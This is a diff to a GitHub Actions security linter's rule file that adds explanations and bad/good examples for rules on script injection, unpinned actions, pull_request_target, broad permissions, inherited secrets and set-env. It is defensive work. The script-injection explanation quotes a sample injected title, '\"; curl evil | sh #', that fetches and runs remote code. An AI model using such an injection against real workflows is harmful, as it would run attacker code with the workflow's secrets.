@@ -13,6 +13,7 @@ id = "gha-script-injection"
 languages = ["GitHub Actions"]
 needle = "${{"
 pattern = '\$\{\{\s*github\.(head_ref|event\.(issue\.(title|body)|pull_request\.(title|body|head\.ref|head\.label)|comment\.body|review\.body|review_comment\.body|discussion\.(title|body)|head_commit\.(message|author\.(name|email))|commits.*\.(message|author)|pages.*\.page_name|workflow_run\.(head_branch|display_title)))'
+exclude = '''^\s*[A-Z_][A-Z0-9_]*:\s*["']?\$\{\{[^}]*\}\}["']?\s*$'''
 match = "raw"
 category = "security"
 severity = "high"
@@ -20,6 +21,12 @@ message = "Untrusted event data expanded straight into the workflow: anyone who 
 fix = "pass it through env: (e.g. TITLE: ${{ github.event.issue.title }}) and use \"$TITLE\" in the script"
 cwe = "CWE-94"
 effort = 15
+explain = "${{ }} expressions are pasted into the script before the shell runs, so an issue title or branch name like `\"; curl evil | sh #` becomes commands, run with the workflow's token and secrets. Pass the value through an environment variable and quote it in the script. Lines that only assign the expression to an UPPER_CASE env variable are not flagged."
+bad = 'run: echo "${{ github.event.issue.title }}"'
+good = '''
+env:
+  TITLE: ${{ github.event.issue.title }}
+run: echo "$TITLE"'''
 
 [[rule]]
 id = "gha-unpinned-action"
@@ -34,6 +41,9 @@ message = "Third-party action pinned to a tag or branch: whoever controls it can
 fix = "pin the full commit SHA (uses: owner/action@<40-char sha> # v1.2.3)"
 cwe = "CWE-829"
 effort = 5
+explain = "A tag or branch like @v2 can be moved by whoever controls the action's repository, and the new code then runs in your workflow with your secrets, as happened with tj-actions/changed-files. A full commit SHA can't be moved. Official actions/ and github/ actions are not flagged."
+bad = '- uses: someone/deploy-action@v2'
+good = '- uses: someone/deploy-action@3f9e3c0a1b2c3d4e5f60718293a4b5c6d7e8f901 # v2.1.0'
 
 [[rule]]
 id = "gha-pull-request-target"
@@ -47,6 +57,9 @@ fix = "use pull_request unless you need secrets; never check out or run the PR's
 cwe = "CWE-829"
 effort = 30
 per_file = true
+explain = "pull_request_target runs in the context of the base repository, with secrets and a write token, even for pull requests from forks. If it checks out and builds the PR's code, any contributor can steal the secrets. Use pull_request unless you need secrets, and never run PR code in a pull_request_target workflow. Labeling or commenting bots that never check out the PR are fine."
+bad = 'on: pull_request_target'
+good = 'on: pull_request'
 
 [[rule]]
 id = "gha-write-all"
@@ -59,6 +72,11 @@ message = "permissions: write-all gives every step full write access to the repo
 fix = "grant only what's needed (e.g. contents: read) at the top, and more per job"
 cwe = "CWE-250"
 effort = 10
+explain = "permissions: write-all gives every step's GITHUB_TOKEN write access to code, releases, packages and more, so any compromised step or action can push to the repository. Grant contents: read at the top and add specific write permissions per job."
+bad = 'permissions: write-all'
+good = '''
+permissions:
+  contents: read'''
 
 [[rule]]
 id = "gha-secrets-inherit"
@@ -71,6 +89,11 @@ message = "secrets: inherit hands every secret to the called workflow"
 fix = "pass only the secrets it needs, by name"
 cwe = "CWE-200"
 effort = 10
+explain = "secrets: inherit passes every repository and organization secret to the called workflow, whether it needs them or not, so a compromised or careless reusable workflow can leak all of them. Pass only the secrets it uses, by name. A called workflow in the same repository that you fully control is lower risk."
+bad = 'secrets: inherit'
+good = '''
+secrets:
+  DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}'''
 
 [[rule]]
 id = "gha-set-env"
@@ -83,3 +106,6 @@ message = "::set-env and ::add-path are disabled because log output could inject
 fix = "append to \"$GITHUB_ENV\" or \"$GITHUB_PATH\" instead"
 cwe = "CWE-77"
 effort = 10
+explain = "The ::set-env and ::add-path workflow commands were disabled because any log output (from a dependency, say) could use them to inject environment variables or PATH entries. Append to $GITHUB_ENV or $GITHUB_PATH instead. There's no false positive: the commands no longer work."
+bad = 'run: echo "::set-env name=VERSION::$TAG"'
+good = 'run: echo "VERSION=$TAG" >> "$GITHUB_ENV"'
